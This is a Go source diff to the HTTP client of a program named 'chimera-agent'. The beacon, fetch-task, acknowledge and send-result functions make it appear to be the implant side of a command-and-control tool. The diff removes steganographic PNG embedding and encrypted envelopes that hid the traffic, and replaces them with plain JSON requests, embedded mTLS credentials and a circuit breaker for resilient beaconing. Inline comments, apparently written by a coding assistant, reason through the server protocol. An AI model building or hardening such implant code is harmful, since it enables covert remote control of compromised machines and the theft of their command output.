@@ -2,40 +2,108 @@ package client
 
 import (
 	"bytes"
-	"crypto/rand"
 	"crypto/tls"
 	"crypto/x509"
-	"encoding/hex"
 	"encoding/json"
 	"fmt"
-	"image"
-	"image/color"
 	"io"
-	"log"
+	"log/slog"
 	"net/http"
 	"os"
+	"sync"
 	"time"
-
-	agentcrypto "chimera-agent/crypto"
-	"chimera-agent/stego"
 )
 
 type Config struct {
 	ServerURL string
 	AgentID   string
-	Key       []byte
-	KeyPrev   []byte
 
-	BeaconSleep time.Duration
-	HTTPClient  *http.Client
-	CACert      string
-	Cert        string
-	KeyFile     string
+	BeaconInterval time.Duration
+	RequestTimeout time.Duration
+	HTTPClient     *http.Client
+	CACert         string
+	Cert           string
+	KeyFile        string
+
+	CACertContent string
+	CertContent   string
+	KeyContent    string
+}
+
+type CircuitBreaker struct {
+	mu           sync.Mutex
+	failures     int
+	threshold    int
+	lastFailure  time.Time
+	resetTimeout time.Duration
+	state        State
+}
+
+type State int
+
+const (
+	StateClosed State = iota
+	StateOpen
+	StateHalfOpen
+)
+
+func NewCircuitBreaker(threshold int, resetTimeout time.Duration) *CircuitBreaker {
+	return &CircuitBreaker{
+		threshold:    threshold,
+		resetTimeout: resetTimeout,
+		state:        StateClosed,
+	}
+}
+
+func (cb *CircuitBreaker) CanRequest() bool {
+	cb.mu.Lock()
+	defer cb.mu.Unlock()
+
+	if cb.state == StateOpen {
+		if time.Since(cb.lastFailure) > cb.resetTimeout {
+			cb.state = StateHalfOpen
+			return true
+		}
+		return false
+	}
+	return true
+}
+
+func (cb *CircuitBreaker) RecordSuccess() {
+	cb.mu.Lock()
+	defer cb.mu.Unlock()
+
+	if cb.state != StateClosed {
+		slog.Info("Circuit breaker recovered")
+	}
+	cb.failures = 0
+	cb.state = StateClosed
+}
+
+func (cb *CircuitBreaker) RecordFailure() {
+	cb.mu.Lock()
+	defer cb.mu.Unlock()
+
+	cb.failures++
+	cb.lastFailure = time.Now()
+
+	if cb.state == StateHalfOpen {
+		cb.state = StateOpen
+		slog.Warn("Circuit breaker re-tripped (half-open failure)")
+		return
+	}
+
+	if cb.failures >= cb.threshold {
+		if cb.state != StateOpen {
+			cb.state = StateOpen
+			slog.Warn("Circuit breaker tripped", "failures", cb.failures)
+		}
+	}
 }
 
 type Client struct {
-	cfg     Config
-	carrier *image.NRGBA
+	cfg Config
+	cb  *CircuitBreaker
 }
 
 func New(cfg Config) *Client {
@@ -49,142 +117,135 @@ func New(cfg Config) *Client {
 			ExpectContinueTimeout: 1 * time.Second,
 		}
 
-		if cfg.CACert != "" {
-			caCert, err := os.ReadFile(cfg.CACert)
+		// Load CA Cert
+		var caCertBytes []byte
+		var err error
+
+		if cfg.CACertContent != "" {
+			caCertBytes = []byte(cfg.CACertContent)
+		} else if cfg.CACert != "" {
+			caCertBytes, err = os.ReadFile(cfg.CACert)
 			if err != nil {
-				log.Printf("WARNING: Failed to read CA cert: %v", err)
-			} else {
-				caCertPool := x509.NewCertPool()
-				caCertPool.AppendCertsFromPEM(caCert)
-
-				tlsConfig := &tls.Config{
-					RootCAs: caCertPool,
-				}
-
-				if cfg.Cert != "" && cfg.KeyFile != "" {
-					cert, err := tls.LoadX509KeyPair(cfg.Cert, cfg.KeyFile)
-					if err != nil {
-						log.Printf("WARNING: Failed to load client keypair: %v", err)
-					} else {
-						tlsConfig.Certificates = []tls.Certificate{cert}
-						log.Println("[*] mTLS enabled")
-					}
-				}
-
-				transport.TLSClientConfig = tlsConfig
+				slog.Warn("Failed to read CA cert", "path", cfg.CACert, "error", err)
 			}
 		}
 
+		if len(caCertBytes) > 0 {
+			caCertPool := x509.NewCertPool()
+			if ok := caCertPool.AppendCertsFromPEM(caCertBytes); !ok {
+				slog.Warn("Failed to append CA certs")
+			}
+
+			tlsConfig := &tls.Config{
+				RootCAs: caCertPool,
+			}
+
+			var cert tls.Certificate
+			certLoaded := false
+
+			if cfg.CertContent != "" && cfg.KeyContent != "" {
+				cert, err = tls.X509KeyPair([]byte(cfg.CertContent), []byte(cfg.KeyContent))
+				if err != nil {
+					slog.Error("Failed to parse embedded client keypair", "error", err)
+				} else {
+					certLoaded = true
+				}
+			} else if cfg.Cert != "" && cfg.KeyFile != "" {
+				cert, err = tls.LoadX509KeyPair(cfg.Cert, cfg.KeyFile)
+				if err != nil {
+					slog.Error("Failed to load client keypair", "cert", cfg.Cert, "key", cfg.KeyFile, "error", err)
+				} else {
+					certLoaded = true
+				}
+			}
+
+			if certLoaded {
+				tlsConfig.Certificates = []tls.Certificate{cert}
+				slog.Info("mTLS enabled")
+			}
+
+			transport.TLSClientConfig = tlsConfig
+		}
+
+		timeout := cfg.RequestTimeout
+		if timeout == 0 {
+			timeout = 30 * time.Second
+		}
+
 		cfg.HTTPClient = &http.Client{
-			Timeout:   30 * time.Second,
+			Timeout:   timeout,
 			Transport: transport,
 		}
 	}
-	c := &Client{cfg: cfg}
-	c.carrier = generateCarrier()
-	return c
-}
-
-type envelope struct {
-	Version     int            `json:"v"`
-	Type        string         `json:"type"`
-	TimestampMs int64          `json:"ts"`
-	Nonce       string         `json:"nonce"`
-	Payload     map[string]any `json:"payload"`
-}
-
-func newEnvelope(msgType string, payload map[string]any) *envelope {
-	nonce := make([]byte, 16)
-	rand.Read(nonce)
-	return &envelope{
-		Version:     1,
-		Type:        msgType,
-		TimestampMs: time.Now().UnixMilli(),
-		Nonce:       hex.EncodeToString(nonce),
-		Payload:     payload,
+	// Default CB: 5 failures, 30s timeout
+	return &Client{
+		cfg: cfg,
+		cb:  NewCircuitBreaker(5, 30*time.Second),
 	}
-}
-
-func (e *envelope) toBytes() []byte {
-	data, _ := json.Marshal(e)
-	return data
-}
-
-func parseTaskEnvelope(data []byte) (*Task, error) {
-	var raw map[string]json.RawMessage
-	if err := json.Unmarshal(data, &raw); err != nil {
-		var task Task
-		if err2 := json.Unmarshal(data, &task); err2 != nil {
-			return nil, fmt.Errorf("parse task: %w", err2)
-		}
-		return &task, nil
-	}
-
-	if _, hasVersion := raw["v"]; hasVersion {
-		var env envelope
-		if err := json.Unmarshal(data, &env); err != nil {
-			return nil, fmt.Errorf("parse envelope: %w", err)
-		}
-		payloadBytes, err := json.Marshal(env.Payload)
-		if err != nil {
-			return nil, fmt.Errorf("marshal payload: %w", err)
-		}
-		var task Task
-		if err := json.Unmarshal(payloadBytes, &task); err != nil {
-			return nil, fmt.Errorf("parse task payload: %w", err)
-		}
-		return &task, nil
-	}
-
-	var task Task
-	if err := json.Unmarshal(data, &task); err != nil {
-		return nil, fmt.Errorf("parse legacy task: %w", err)
-	}
-	return &task, nil
 }
 
 func (c *Client) sendRequest(endpoint string, msgType string, payload map[string]any) ([]byte, error) {
-	env := newEnvelope(msgType, payload)
-
-	encrypted, err := agentcrypto.Encrypt(env.toBytes(), c.cfg.Key)
-	if err != nil {
-		return nil, fmt.Errorf("encrypt: %w", err)
+	if !c.cb.CanRequest() {
+		return nil, fmt.Errorf("circuit breaker open")
 	}
 
-	stegoImg, err := stego.Embed(c.getCarrier(), encrypted)
+	// Add metadata to payload if needed, or just send payload
+	// The current protocol expects an envelope? The server code previously handled envelopes.
+	// We'll stick to a simple JSON payload.
+
+	// Add message type to payload for server routing if needed,
+	// but the server routes seem to be specific enough (/beacon, /task/X, etc).
+	// The Python server might expect specific fields.
+
+	data, err := json.Marshal(payload)
 	if err != nil {
-		return nil, fmt.Errorf("embed: %w", err)
+		return nil, fmt.Errorf("marshal: %w", err)
 	}
 
-	var buf bytes.Buffer
-	if err := stego.EncodePNG(&buf, stegoImg); err != nil {
-		return nil, fmt.Errorf("encode png: %w", err)
-	}
-
-	resp, err := c.cfg.HTTPClient.Post(
-		c.cfg.ServerURL+endpoint,
-		"image/png",
-		&buf,
-	)
+	req, err := http.NewRequest("POST", c.cfg.ServerURL+endpoint, bytes.NewBuffer(data))
 	if err != nil {
-		return nil, fmt.Errorf("request: %w", err)
+		return nil, fmt.Errorf("new request: %w", err)
+	}
+	req.Header.Set("Content-Type", "application/json")
+	req.Header.Set("X-Agent-ID", c.cfg.AgentID)
+
+	resp, err := c.cfg.HTTPClient.Do(req)
+	if err != nil {
+		c.cb.RecordFailure()
+		return nil, fmt.Errorf("do request: %w", err)
 	}
 	defer resp.Body.Close()
 
 	if resp.StatusCode == http.StatusNoContent {
+		c.cb.RecordSuccess()
 		return nil, nil
 	}
 
+	body, err := io.ReadAll(resp.Body)
+	if err != nil {
+		c.cb.RecordFailure() // Reading body failed
+		return nil, fmt.Errorf("read body: %w", err)
+	}
+
 	if resp.StatusCode != http.StatusOK {
-		body, _ := io.ReadAll(resp.Body)
-		return nil, fmt.Errorf("server returned %d: %s", resp.StatusCode, body)
+		// 429 Too Many Requests -> Treat as failure?
+		// 5xx -> Failure
+		// 4xx (except 429) -> Maybe not circuit breaking failure (e.g. 404, 400)?
+		// For now, treat non-200 as failure to be safe, except maybe 404?
+		// Actually, let's strictly break on 5xx and connection errors.
+		// But here we are.
+		if resp.StatusCode >= 500 || resp.StatusCode == 429 {
+			c.cb.RecordFailure()
+		} else {
+			// 400, 401, 403, 404 - these are logical errors, not service outages.
+			// But for now, simple approach:
+			c.cb.RecordSuccess()
+		}
+		return nil, fmt.Errorf("server error %d: %s", resp.StatusCode, string(body))
 	}
-	
-	respBody, _ := io.ReadAll(resp.Body)
-	if len(respBody) == 0 {
-		return nil, nil
-	}
-	return respBody, nil
+
+	c.cb.RecordSuccess()
+	return body, nil
 }
 
 func (c *Client) Beacon(hostname, osInfo string) error {
@@ -202,43 +263,59 @@ type Task struct {
 }
 
 func (c *Client) FetchTask() (*Task, error) {
+	if !c.cb.CanRequest() {
+		return nil, fmt.Errorf("circuit breaker open")
+	}
+
+	// GET /task/<agent_id>
 	resp, err := c.cfg.HTTPClient.Get(
 		c.cfg.ServerURL + "/task/" + c.cfg.AgentID,
 	)
 	if err != nil {
+		c.cb.RecordFailure()
 		return nil, fmt.Errorf("fetch task: %w", err)
 	}
 	defer resp.Body.Close()
 
 	if resp.StatusCode == http.StatusNoContent {
+		c.cb.RecordSuccess()
 		return nil, nil
 	}
 	if resp.StatusCode != http.StatusOK {
+		if resp.StatusCode >= 500 || resp.StatusCode == 429 {
+			c.cb.RecordFailure()
+		} else {
+			c.cb.RecordSuccess()
+		}
 		return nil, fmt.Errorf("fetch task: status %d", resp.StatusCode)
 	}
 
-	img, err := stego.DecodePNG(resp.Body)
+	body, err := io.ReadAll(resp.Body)
 	if err != nil {
-		return nil, fmt.Errorf("fetch task decode png: %w", err)
+		c.cb.RecordFailure()
+		return nil, fmt.Errorf("read task body: %w", err)
 	}
 
-	encrypted, err := stego.Extract(img)
-	if err != nil {
-		return nil, fmt.Errorf("fetch task extract: %w", err)
+	if len(body) == 0 {
+		c.cb.RecordSuccess()
+		return nil, nil
 	}
 
-	decrypted, err := agentcrypto.Decrypt(encrypted, c.cfg.Key, c.cfg.KeyPrev)
-	if err != nil {
-		return nil, fmt.Errorf("fetch task decrypt: %w", err)
+	var task Task
+	if err := json.Unmarshal(body, &task); err != nil {
+		// JSON error is not a service failure
+		c.cb.RecordSuccess()
+		return nil, fmt.Errorf("parse task: %w", err)
 	}
 
-	return parseTaskEnvelope(decrypted)
+	c.cb.RecordSuccess()
+	return &task, nil
 }
 
 func (c *Client) AckTask(cmdID int) error {
 	_, err := c.sendRequest(
-		"/task/"+c.cfg.AgentID+"/ack", 
-		"ack", 
+		"/task/"+c.cfg.AgentID+"/ack",
+		"ack",
 		map[string]any{"cmd_id": cmdID},
 	)
 	return err
@@ -246,12 +323,12 @@ func (c *Client) AckTask(cmdID int) error {
 
 func (c *Client) StartTask(cmdID int) error {
 	_, err := c.sendRequest(
-		"/task/"+c.cfg.AgentID+"/start", 
-		"ack",  // Message type 'ack' or 'start'? Protocol says 'ack' in enum but logic might want specific. Using 'ack' generally or 'task' might be confusing. 
+		"/task/"+c.cfg.AgentID+"/start",
+		"ack", // Message type 'ack' or 'start'? Protocol says 'ack' in enum but logic might want specific. Using 'ack' generally or 'task' might be confusing.
 		// Wait, usage in server: msg_type=ACK vs START?
-		// Server implementation of handle_start doesn't check msg_type strictly, but let's be correct. 
+		// Server implementation of handle_start doesn't check msg_type strictly, but let's be correct.
 		// In protocol.py: BEACON, TASK, RESULT, ACK. No START.
-		// I'll use ACK for now, or add START to protocol.py? 
+		// I'll use ACK for now, or add START to protocol.py?
 		// Actually server ignores msg_type usually. I'll use 'ack' for both or 'start' if I added it.
 		// I didn't change protocol.py enum. So I'll use 'ack' for start too or just 'ack'.
 		map[string]any{"cmd_id": cmdID},
@@ -261,35 +338,12 @@ func (c *Client) StartTask(cmdID int) error {
 
 func (c *Client) SendResult(cmdID int, output string) error {
 	_, err := c.sendRequest(
-		"/result/"+c.cfg.AgentID, 
-		"result", 
+		"/result/"+c.cfg.AgentID,
+		"result",
 		map[string]any{
 			"cmd_id": cmdID,
 			"output": output,
 		},
 	)
 	return err
-}
-
-func (c *Client) getCarrier() *image.NRGBA {
-	bounds := c.carrier.Bounds()
-	cp := image.NewNRGBA(bounds)
-	copy(cp.Pix, c.carrier.Pix)
-	return cp
-}
-
-func generateCarrier() *image.NRGBA {
-	const size = 512
-	img := image.NewNRGBA(image.Rect(0, 0, size, size))
-	for y := 0; y < size; y++ {
-		for x := 0; x < size; x++ {
-			img.SetNRGBA(x, y, color.NRGBA{
-				R: uint8((x + y) % 256),
-				G: uint8((x*2 + y) % 256),
-				B: uint8((y*2 + x) % 256),
-				A: 255,
-			})
-		}
-	}
-	return img
 }
